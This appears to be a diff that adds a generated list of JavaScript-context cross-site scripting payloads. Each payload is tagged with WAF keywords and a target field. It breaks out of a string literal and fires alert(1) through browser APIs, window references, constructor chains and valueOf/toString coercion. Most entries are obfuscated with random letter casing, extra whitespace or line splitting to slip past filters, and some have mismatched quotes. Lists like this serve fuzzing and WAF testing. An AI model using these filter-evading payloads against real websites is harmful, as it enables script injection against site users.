+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]'; customElements.define('x-x', class extends HTMLElement { connectedCallback() { aLeRt(1) } }); //
+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]' ;  customElements.define ( 'x-x', class extends HTMLElement  {  connectedCallback (  )   {  alert ( 1 )   }   }  )  ;  //
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'; new MutationObserver(function(){alert(1)}).observe(document.body, {attributes: true}); //
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'; new MutationObserver(FUNcTiOn(){ALERt(1)}).observe(document.body, {attributes: true}); //
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'; new MutationObserver(FuNctION(){aLeRt(1)}).observe(DocUmENt.body, {attributes: true}); //
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'; new MuTationOBserver(fuNCtIOn(){aleRt(1)}).ObSeRVE(DoCuMenT.BodY, {AtTRiButES: trUE}); //
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'	;		new	MutationObserver	(	function	(		)		{	alert	(	1	)		}		)	.observe	(	document.body,		{	attributes	:		true	}		)		;		//
+[WAF:script|FIELD:mutation|CONTEXT:js|ENCODING:utf8]'; New MUtAtIonObSErVer(fUNCTioN(){ALert(1)}).obsErVe(dOcUMENt.boDy, {ATtributes: true}); //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]'; new IntersectionObserver(function(){alert(1)}).observe(document.body); //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]' ;  new IntersectionObserver ( function (  )  { alert ( 1 )  }  ) .observe ( document.body )  ;  //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]'; neW intErseCtionObSeRVer(funcTion(){alerT(1)}).Observe(dOcUMeNt.boDy); //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]'; new IntersectionObserver(FuncTion(){alErT(1)}).observe(doCUMENt.body); //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]'; NEW intersecTiOnoBservEr(FunCtion(){aLERt(1)}).oBSerVe(dOCuMENT.body); //
+[WAF:onerror|FIELD:intersection|CONTEXT:js|ENCODING:utf8]'; new IntersectionObserver(fuNcTIOn(){ALERt(1)}).observe(DoCUMent.body); //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]'; new ResizeObserver(function(){alert(1)}).observe(document.body); //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]'; new ResizeObserver(fUnCtION(){aLeRT(1)}).observe(dOCUMenT.body); //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]'; new RESizeOBservEr(fuNctiON(){Alert(1)}).oBserve(DOCuMEnT.bOdy); //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]'; new ResizeoBserveR(funCtion(){AleRT(1)}).obseRve(doCumeNt.BODY); //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]' ;  new ResizeObserver ( function (  )  { alert ( 1 )  }  ) .observe ( document.body )  ;  //
+[WAF:|FIELD:resize|CONTEXT:js|ENCODING:utf8]'; new ResizeObserver(FunCTiOn(){aLERT(1)}).observe(DOcumeNT.body); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; navigator.clipboard.writeText('<script>alert(1)</script>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; nAvIgatoR.clipboarD.wRiteTExT('<SCriPt>AlerT(1)</sCRIPt>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; navigator.clipboard.writeText('<SCrIPt>alERT(1)</SCrIPt>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; navigator.clipboard.writeText('<ScriPt>alert(1)</ScriPt>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; navigator.clipboard.writeText('<SCRIpt>AlErt(1)</SCRIpt>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]'; navIgaTOr.cLipBOard.wRitETeXT('<SCRiPT>aleRt(1)</SCRiPT>'); //
+[WAF:script,alert|FIELD:clipboard|CONTEXT:js|ENCODING:utf8]' ;  navigator.clipboard.writeText ( ' <script> alert ( 1 )  </script> ' )  ;  //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]'; navigator.geolocation.getCurrentPosition(function(){alert(1)}); //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]' ;  navigator.geolocation.getCurrentPosition ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]'; navigator.geolocation.getCurrentPosition(fuNctioN(){alErT(1)}); //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]'; navigator.geolocation.getCurrentPosition(fuNctIon(){ALERT(1)}); //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]'; naViGAToR.gEolocAtion.getCuRrEntPosition(FunCtiON(){ALErt(1)}); //
+[WAF:script,onerror|FIELD:geolocation|CONTEXT:js|ENCODING:utf8]'; nAvigator.geolOCation.GEtCurReNTPoSITIon(functiOn(){AlErt(1)}); //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]'; Notification.requestPermission(function(){alert(1)}); //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]'; NOTificatIOn.requEstpermISSion(fUnctIon(){alert(1)}); //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]' ;  Notification.requestPermission ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]'; Notification.requestPermission(FUNCtiOn(){ALERt(1)}); //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]'; NotifICatIOn.requestPeRmISSion(FUnCTIon(){ALERT(1)}); //
+[WAF:alert,onerror|FIELD:notifications|CONTEXT:js|ENCODING:utf8]'; Notification.requestPermission(fUNCTiON(){aLERt(1)}); //
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'; navigator.getBattery().then(function(){alert(1)}); //
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'; navigator.getBattery().then(fuNCTION(){aleRT(1)}); //
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'
+;
+
+navigator.getBattery
+(
+
+)
+.then
+(
+function
+(
+
+)
+
+{
+alert
+(
+1
+)
+
+}
+
+)
+
+;
+
+//
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'; nAVigator.getBatTEry().TheN(funCTioN(){aLert(1)}); //
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'; nAVigAtoR.gEtBatTErY().then(fUNctiOn(){alErT(1)}); //
+[WAF:script|FIELD:battery|CONTEXT:js|ENCODING:utf8]'; navigator.getBattery().then(fuNCtion(){alErT(1)}); //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'; navigator.vibrate = function(){alert(1)}; //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'; naviGator.viBrAte = function(){AlErt(1)}; //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'; navigator.vibrate = FunctiON(){AlERt(1)}; //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'; naVigator.vIbRate = funCtIoN(){ALErt(1)}; //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'; navigator.vibrate = FUNcTIon(){aLert(1)}; //
+[WAF:onerror|FIELD:vibration|CONTEXT:js|ENCODING:utf8]'	;		navigator.vibrate		=		function	(		)		{	alert	(	1	)		}		;		//
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]'; navigator.bluetooth.requestDevice({filters: []}).then(function(){alert(1)}); //
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]'; NAvigatOR.BlUetooTH.requEstDevice({fiLters: []}).ThEn(fUnction(){aLERT(1)}); //
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]'; navigator.bluetooth.requestDevice({filters: []}).then(FUNCTion(){aLeRt(1)}); //
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]'; navigator.bluetooth.requestDevice({filters: []}).then(FunctIOn(){ALErT(1)}); //
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]'; navIgAtOR.bluEtOoTh.reQuEsTdevIcE({fIlters: []}).TheN(functIon(){aLeRt(1)}); //
+[WAF:|FIELD:bluetooth|CONTEXT:js|ENCODING:utf8]' ;  navigator.bluetooth.requestDevice (  { filters :  [] }  ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]'; navigator.usb.requestDevice({filters: []}).then(function(){alert(1)}); //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]'; nAViGator.usb.RequeSTdevice({filTers: []}).then(fuNctiOn(){aleRt(1)}); //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]' ;  navigator.usb.requestDevice (  { filters :  [] }  ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]'; navigator.usb.requestDevice({filters: []}).then(funCTIon(){aLERt(1)}); //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]'; navigator.usb.requestDevice({filters: []}).then(FUNCTIoN(){ALerT(1)}); //
+[WAF:script,alert|FIELD:usb|CONTEXT:js|ENCODING:utf8]'; NAViGaTOr.usB.rEQUESTDeVice({filTers: []}).theN(FUnCTiOn(){ALerT(1)}); //
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'; navigator.nfc.watch(function(){alert(1)}); //
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'; naVigator.NfC.WaTch(fUnCtIon(){alert(1)}); //
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'	;		navigator.nfc.watch	(	function	(		)		{	alert	(	1	)		}		)		;		//
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'; navigator.nfc.watch(FUNcTioN(){aleRt(1)}); //
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'; navigator.nfc.watch(function(){ALERT(1)}); //
+[WAF:script,onerror|FIELD:nfc|CONTEXT:js|ENCODING:utf8]'; navigAToR.nfc.watcH(FUnCTioN(){AlErt(1)}); //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]'; navigator.wakeLock.request('screen').then(function(){alert(1)}); //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]'; nAvigatOr.wAkeloCk.RequeSt('SCREeN').thEN(FuNctIon(){alerT(1)}); //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]'; naVIgaTor.wakeLock.ReqUest('sCrEEn').thEn(FUnctIon(){aleRt(1)}); //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]'; navigator.wakeLock.request('screen').then(fUNCTioN(){ALeRt(1)}); //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]' ;  navigator.wakeLock.request ( 'screen' ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:alert,onerror|FIELD:wake|CONTEXT:js|ENCODING:utf8]'; navigator.wakeLock.request('screen').then(FUNCTIoN(){aLErt(1)}); //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]'; document.fonts.load('1em x').then(function(){alert(1)}); //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]' ;  document.fonts.load ( '1em x' ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]'; documeNt.fonTs.load('1Em X').thEN(FUnCTIon(){aLerT(1)}); //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]'; DOCUMENt.fonts.load('1em x').then(FUncTIOn(){AlErt(1)}); //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]'; doCUMenT.fonts.load('1em x').then(fuNCtion(){aLErt(1)}); //
+[WAF:script|FIELD:font|CONTEXT:js|ENCODING:utf8]'; DOCumenT.fonts.Load('1em x').theN(funCtION(){alErt(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]'; new PaymentRequest([{supportedMethods: 'basic-card'}], {total: {label: 'x', amount: {currency: 'USD', value: '0'}}}).show().catch(function(){alert(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]'; nEw PaYmenTREQuest([{suppOrTedMEThoDs: 'basIC-caRD'}], {totaL: {LABeL: 'x', amouNt: {CuRRenCY: 'UsD', VALue: '0'}}}).Show().Catch(function(){AlerT(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]'; new PaymentRequest([{supportedMethods: 'basic-card'}], {total: {label: 'x', amount: {currency: 'USD', value: '0'}}}).show().catch(FUnCtiON(){ALeRt(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]`; new PaymentRequest([{supportedMethods: `basic-card`}], {total: {label: `x`, amount: {currency: `USD`, value: `0'}}}).show().catch(function(){alert(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]'; new PaymentRequest([{supportedMethods: 'basic-card'}], {total: {label: 'x', amount: {currency: 'USD', value: '0'}}}).show().catch(fuNcTioN(){aLert(1)}); //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]' ;  new PaymentRequest ( [ { supportedMethods :  'basic-card' } ],  { total :   { label :  'x', amount :   { currency :  'USD', value :  '0' }  }  }  ) .show (  ) .catch ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:onerror|FIELD:payment|CONTEXT:js|ENCODING:utf8]'; New PaymeNTrEqUest([{sUPpOrTedMethods: 'basic-carD'}], {totAl: {laBeL: 'X', amount: {cUrRENcY: 'Usd', value: '0'}}}).SHow().CAtch(FUNcTiOn(){alErT(1)}); //
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.get({password: true}).then(function(){alert(1)}); //
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'; nAvigator.CredentIaLs.get({PAsswoRD: True}).thEn(FuNCTiON(){AlErt(1)}); //
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.get({password: true}).then(fuNctIoN(){ALerT(1)}); //
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'
+;
+
+navigator.credentials.get
+(
+
+{
+password
+:
+
+true
+}
+
+)
+.then
+(
+function
+(
+
+)
+
+{
+alert
+(
+1
+)
+
+}
+
+)
+
+;
+
+//
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'; navIgAtor.cReDenTiaLs.geT({PassWOrd: TrUe}).THen(functiOn(){aleRT(1)}); //
+[WAF:|FIELD:credential|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.get({password: true}).then(funCtion(){ALeRt(1)}); //
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.create({publicKey: {}}).then(function(){alert(1)}); //
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.create({publicKey: {}}).then(fuNCTIon(){alerT(1)}); //
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'	;		navigator.credentials.create	(		{	publicKey	:			{		}		}		)	.then	(	function	(		)		{	alert	(	1	)		}		)		;		//
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'; navigator.credentials.create({publicKey: {}}).then(FunCTion(){aleRT(1)}); //
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'; NAVigaTor.crEDEntials.creatE({publicKEy: {}}).THen(fUNCtiON(){alert(1)}); //
+[WAF:script,alert|FIELD:webauthn|CONTEXT:js|ENCODING:utf8]'; naVIGator.creDEntiALs.create({Publickey: {}}).then(FUNction(){alerT(1)}); //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]'; navigator.mediaDevices.getUserMedia({video: true}).then(function(){alert(1)}); //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]'; navigator.mediaDevices.getUserMedia({video: true}).then(fuNcTiOn(){aLErt(1)}); //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]' ;  navigator.mediaDevices.getUserMedia (  { video :  true }  ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]'; naVigator.mediadEvIces.getUseRmEDia({viDeo: true}).THeN(FUnCtioN(){alerT(1)}); //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]'; navigator.mediaDevices.getUserMedia({video: true}).then(FuNcTIon(){AlERT(1)}); //
+[WAF:script,onerror|FIELD:media|CONTEXT:js|ENCODING:utf8]'; NavigAtor.mEdiadevIceS.geTUsERmeDiA({viDeo: truE}).then(FunctIoN(){alerT(1)}); //
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'; navigator.requestMIDIAccess().then(function(){alert(1)}); //
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'; nAvigAtOR.rEquestMidIaCcEss().Then(functiOn(){alERT(1)}); //
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'
+;
+
+navigator.requestMIDIAccess
+(
+
+)
+.then
+(
+function
+(
+
+)
+
+{
+alert
+(
+1
+)
+
+}
+
+)
+
+;
+
+//
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'; navigator.requestMIDIAccess().then(fUnCTiON(){ALERt(1)}); //
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'; navigator.requestMIDIAccess().then(FunctIoN(){aLErt(1)}); //
+[WAF:alert,onerror|FIELD:midi|CONTEXT:js|ENCODING:utf8]'; NavigATor.ReqUestMIdiACcEss().theN(fuNCTioN(){aleRt(1)}); //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]'; navigator.hid.requestDevice({filters: []}).then(function(){alert(1)}); //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]'; navigator.hid.requestDevice({filters: []}).then(FUNcTION(){aLerT(1)}); //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]' ;  navigator.hid.requestDevice (  { filters :  [] }  ) .then ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]'; naVIgatoR.hiD.ReQUestDEvice({filTeRs: []}).tHEn(FUnctIon(){aLeRt(1)}); //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]'; navigator.hid.requestDevice({filters: []}).then(FunCTiOn(){alert(1)}); //
+[WAF:script|FIELD:hid|CONTEXT:js|ENCODING:utf8]'; naVigator.HId.rEquestdeVICe({fiLTErS: []}).thEn(FunCtION(){AleRt(1)}); //
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'; navigator.serial.requestPort().then(function(){alert(1)}); //
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'
+;
+
+navigator.serial.requestPort
+(
+
+)
+.then
+(
+function
+(
+
+)
+
+{
+alert
+(
+1
+)
+
+}
+
+)
+
+;
+
+//
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'; naviGaToR.Serial.requestPOrT().thEN(fuNctIoN(){aleRt(1)}); //
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'; navigator.serial.requestPort().then(FuNCTioN(){ALeRT(1)}); //
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'; navigator.serial.requestPort().then(FUnctIon(){ALErT(1)}); //
+[WAF:onerror|FIELD:serial|CONTEXT:js|ENCODING:utf8]'; navIgatOr.seRial.REquesTPort().THen(FunCtiOn(){Alert(1)}); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'; window.open('javascript:alert(1)'); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'; wIndow.open('JAvAsCRIPt:alErt(1)'); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'; Window.Open('javascript:aLert(1)'); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'; WINDOW.Open('javasCrIpt:ALErT(1)'); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'; winDOw.open('javASCrIPT:AlErT(1)'); //
+[WAF:|FIELD:window|CONTEXT:js|ENCODING:utf8]'	;		window.open	(	'javascript	:	alert	(	1	)	'	)		;		//
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; var w = open(); w.document.write('<script>alert(1)</script>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; var W = open(); w.DOCuMent.WrIte('<sCRIpT>aLErt(1)</sCRIpT>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; var w = open(); w.document.write('<ScRIPt>alert(1)</ScRIPt>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; var w = open(); w.DOCumENT.write('<sCripT>aLerT(1)</sCripT>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'
+;
+
+var
+w
+
+=
+
+open
+(
+
+)
+
+;
+
+w.document.write
+(
+'
+<script>
+alert
+(
+1
+)
+
+</script>
+'
+)
+
+;
+
+//
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]`; var w = open(); w.document.write(`<script>alert(1)</script>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; vAr w = oPEn(); w.doCuMenT.write('<sCript>aLErt(1)</script>'); //
+[WAF:script,alert|FIELD:popup|CONTEXT:js|ENCODING:utf8]'; var w = open(); w.dOcument.write('<sCRipT>aleRt(1)</sCRipT>'); //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]'; opener.alert(1); //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]' ;  opener.alert ( 1 )  ;  //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]'; opener.alerT(1); //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]'; OPEneR.alERt(1); //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]'; opener.aLErT(1); //
+[WAF:script,onerror|FIELD:opener|CONTEXT:js|ENCODING:utf8]'; OpEner.aLErt(1); //
+[WAF:alert,onerror|FIELD:parent|CONTEXT:js|ENCODING:utf8]'; parent.alert(1); //
+[WAF:alert,onerror|FIELD:parent|CONTEXT:js|ENCODING:utf8]'; parent.alERT(1); //
+[WAF:alert,onerror|FIELD:parent|CONTEXT:js|ENCODING:utf8]'; parent.alErt(1); //
+[WAF:alert,onerror|FIELD:parent|CONTEXT:js|ENCODING:utf8]'	;		parent.alert	(	1	)		;		//
+[WAF:alert,onerror|FIELD:parent|CONTEXT:js|ENCODING:utf8]'; parent.aLErt(1); //
+[WAF:script|FIELD:top|CONTEXT:js|ENCODING:utf8]'; top.alert(1); //
+[WAF:script|FIELD:top|CONTEXT:js|ENCODING:utf8]'; top.alERT(1); //
+[WAF:script|FIELD:top|CONTEXT:js|ENCODING:utf8]'; top.AleRt(1); //
+[WAF:script|FIELD:top|CONTEXT:js|ENCODING:utf8]'; tOp.aLErt(1); //
+[WAF:script|FIELD:top|CONTEXT:js|ENCODING:utf8]' ;  top.alert ( 1 )  ;  //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]'; frames[0].alert(1); //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]'; frames[0].AlerT(1); //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]'; frames[0].aleRT(1); //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]' ;  frames[0].alert ( 1 )  ;  //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]'; fRameS[0].alert(1); //
+[WAF:onerror|FIELD:frames|CONTEXT:js|ENCODING:utf8]'; FRaMEs[0].alerT(1); //
+[WAF:|FIELD:self|CONTEXT:js|ENCODING:utf8]'; self.alert(1); //
+[WAF:|FIELD:self|CONTEXT:js|ENCODING:utf8]'; self.ALErt(1); //
+[WAF:|FIELD:self|CONTEXT:js|ENCODING:utf8]'; self.AlerT(1); //
+[WAF:|FIELD:self|CONTEXT:js|ENCODING:utf8]'; self.aleRT(1); //
+[WAF:|FIELD:self|CONTEXT:js|ENCODING:utf8]'	;		self.alert	(	1	)		;		//
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'; globalThis.alert(1); //
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'	;		globalThis.alert	(	1	)		;		//
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'; gLoBaltHIs.aLert(1); //
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'; globalThis.aLErt(1); //
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'; globalThis.ALeRT(1); //
+[WAF:script,alert|FIELD:global|CONTEXT:js|ENCODING:utf8]'; gloBalthis.alERT(1); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]'; [].constructor.constructor('alert(1)')(); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]'; [].ConStRuctor.ConsTrucToR('aLERT(1)')(); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]'; [].constructor.constructor('aLERT(1)')(); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]'; [].cOnStructOr.constrUctOr('aLert(1)')(); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]'; [].constructor.constructor('aLERt(1)')(); //
+[WAF:script,onerror|FIELD:constructor|CONTEXT:js|ENCODING:utf8]' ;  [].constructor.constructor ( 'alert ( 1 ) ' )  (  )  ;  //
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'; [].__proto__.__defineGetter__('x', function(){alert(1)}); //
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'; [].__pROto__.__definEgEttEr__('X', FunctIoN(){aLert(1)}); //
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'; [].__proto__.__defineGetter__('x', fuNctION(){ALErT(1)}); //
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'; [].__proto__.__defineGetter__('x', FuNCtion(){AleRT(1)}); //
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'
+;
+
+[].__proto__.__defineGetter__
+(
+'x',
+function
+(
+
+)
+
+{
+alert
+(
+1
+)
+
+}
+
+)
+
+;
+
+//
+[WAF:alert,onerror|FIELD:proto|CONTEXT:js|ENCODING:utf8]'; [].__protO__.__dEFINEgeTtER__('x', funcTiOn(){alERt(1)}); //
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'; var o = {valueOf: function(){alert(1)}}; o + ''; //
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'; var o = {valueOf: fuNCTion(){alert(1)}}; o + ''; //
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'	;		var	o		=			{	valueOf	:		function	(		)		{	alert	(	1	)		}		}		;		o	+	''	;		//
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'; vaR o = {vAlueOf: fUNCtioN(){AlErT(1)}}; o + ''; //
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'; var o = {valueOf: funcTioN(){alert(1)}}; o + ''; //
+[WAF:script|FIELD:valueOf|CONTEXT:js|ENCODING:utf8]'; vAR o = {valuEOf: FuNction(){Alert(1)}}; o + ''; //
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'; var o = {toString: function(){alert(1)}}; o + ''; //
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'; var o = {toString: funcTIOn(){AlErT(1)}}; o + ''; //
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]`; var o = {toString: function(){alert(1)}}; o + `'; //
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'	;		var	o		=			{	toString	:		function	(		)		{	alert	(	1	)		}		}		;		o	+	''	;		//
+[WAF:onerror|FIELD:toString|CONTEXT:js|ENCODING:utf8]'; VaR o = {ToSTRIng: fUnCtiOn(){aLErT(1)}}; o + ''; //
